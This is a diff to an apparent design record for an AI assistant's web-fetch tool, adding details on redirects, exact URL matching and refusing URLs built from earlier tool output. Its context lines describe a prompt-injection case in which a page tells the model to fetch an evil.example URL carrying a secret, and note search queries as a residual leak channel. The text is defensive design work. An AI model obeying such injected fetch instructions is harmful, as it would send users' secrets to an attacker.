@@ -86,6 +86,18 @@ internet went through the Phase 15 declarative HTTP executor
    24 h retention). Anything else is refused `url_not_provided` with a
    Friday template. A page that tells the model to fetch
    `https://evil.example/?q=<secret>` therefore gets nothing fetched.
+   *As landed (branch 3, `feat/p17-web-fetch`):* a redirect that is not a
+   same-host https hop is **not followed**; its target is returned as a
+   listed link (when it passes the result-URL rules), so the owner's next
+   turn may open it under rule (b) — no host is reached that the
+   provenance rule did not admit. Matching is exact after normalisation
+   (no prefix match). The connector framework carries the context through
+   `ToolPolicy.accepts_context` with two Friday hooks (`context_check`
+   before the network, `remember` on an ok result); sync reads only until
+   the browser (D4) needs it for async reads. In a flow, rule (a)'s "own
+   words" are the step's literal argument text (`ReadToolSpec.flow_context`):
+   a URL rendered from an earlier step's output is refused. The fetched
+   URL is never audited (keyed argument digest only).
 
 ## Consequences
 - **Residual risk: the search query is an outbound channel.** Whatever the
